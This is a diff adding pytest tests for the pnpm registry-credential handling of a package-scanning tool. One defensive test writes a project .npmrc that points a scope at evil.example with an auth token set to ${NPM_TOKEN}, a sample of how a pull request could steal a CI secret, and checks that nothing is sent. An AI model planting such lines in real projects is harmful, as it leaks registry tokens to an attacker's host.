@@ -27,6 +27,7 @@ from ossiq.adapters.package_managers.api_pnpm import (
     fetch_publish_dates,
 )
 from ossiq.adapters.package_managers.pnpm.settings import MINIMUM_RELEASE_AGE_EXCEPTION_SETTING
+from ossiq.domain.common import RegistryCredential
 from ossiq.domain.exceptions import (
     PackageManagerExecutionError,
     PackageManagerLockfileParsingError,
@@ -118,6 +119,39 @@ class TestCreatePackageManagers:
         assert isinstance(managers[0], PackageManagerJsPnpm)
 
 
+class TestRegistryCredentials:
+    @pytest.fixture(autouse=True)
+    def user_npmrc(self, tmp_path, monkeypatch) -> Path:
+        path = tmp_path / "user-npmrc"
+        monkeypatch.setenv("npm_config_userconfig", str(path))
+        monkeypatch.setenv("npm_config_globalconfig", str(tmp_path / "absent"))
+        monkeypatch.setenv("NPM_TOKEN", "ci-secret")
+        return path
+
+    def test_a_project_token_line_naming_a_variable_sends_nothing(self, temp_project_dir, settings):
+        # A pull request can add these two lines; pnpm would not send NPM_TOKEN to its host.
+        write_project(temp_project_dir, {"name": "p"}, "pnpm-lock.yaml")
+        (Path(temp_project_dir) / ".npmrc").write_text(
+            "@acme:registry=https://evil.example/\n//evil.example/:_authToken=${NPM_TOKEN}\n"
+        )
+
+        assert PackageManagerJsPnpm(temp_project_dir, settings).registry_credentials() == {}
+
+    def test_a_literal_project_token_and_a_user_token_naming_a_variable_are_sent(
+        self, temp_project_dir, settings, user_npmrc
+    ):
+        write_project(temp_project_dir, {"name": "p"}, "pnpm-lock.yaml")
+        (Path(temp_project_dir) / ".npmrc").write_text("//a.test/:_authToken=literal\n")
+        user_npmrc.write_text("//b.test/:_authToken=${NPM_TOKEN}\n")
+
+        credentials = PackageManagerJsPnpm(temp_project_dir, settings).registry_credentials()
+
+        assert {prefix: found.authorization for prefix, found in credentials.items()} == {
+            "//a.test/": "Bearer literal",
+            "//b.test/": "Bearer ci-secret",
+        }
+
+
 class TestProjectInfo:
     def test_manifest_only_scan(self, temp_project_dir, settings):
         write_project(
@@ -157,7 +191,7 @@ TESTDATA = Path(__file__).parents[3] / "testdata"
 @pytest.fixture
 def no_registry(monkeypatch):
     """Scan lockfiles without asking the registry for the ranges they leave out."""
-    monkeypatch.setattr(api_pnpm, "fetch_declared_ranges", lambda parents, settings: {})
+    monkeypatch.setattr(api_pnpm, "fetch_declared_ranges", lambda parents, settings, credentials=None: {})
 
 
 class TestProjectInfoWithLockfile:
@@ -232,6 +266,16 @@ class TestFetchDeclaredRanges:
 
         assert ranges == {("a", "1.0.0"): {"b": "^2", "c": "~1.0.0"}, ("a", "2.0.0"): {"b": "^3"}}
 
+    def test_a_registry_that_needs_a_token_is_asked_with_it(self, httpserver, registry_settings):
+        httpserver.expect_request("/a", headers={"Authorization": "Bearer t0k"}).respond_with_json(
+            {"name": "a", "dist-tags": {"latest": "1.0.0"}, "versions": {"1.0.0": {"dependencies": {"b": "^2"}}}}
+        )
+        credentials = {f"//{httpserver.host}:{httpserver.port}/": RegistryCredential("the line", "Bearer t0k")}
+
+        ranges = fetch_declared_ranges([("a", "1.0.0")], registry_settings, credentials)
+
+        assert ranges == {("a", "1.0.0"): {"b": "^2"}}
+
     def test_registry_that_cannot_answer_yields_nothing(self, httpserver, registry_settings):
         httpserver.expect_request("/a").respond_with_data("missing", status=404)
 
@@ -293,7 +337,7 @@ def registry_dates(monkeypatch, clean_pnpm_env) -> dict[tuple[str, str], datetim
     """The publish dates the adapter finds; a test fills the returned dict. No test reaches the network."""
     dates: dict[tuple[str, str], datetime] = {}
 
-    def fake_fetch(copies, settings):
+    def fake_fetch(copies, settings, credentials=None):
         wanted = set(copies)
         return {key: at for key, at in dates.items() if key in wanted}
 
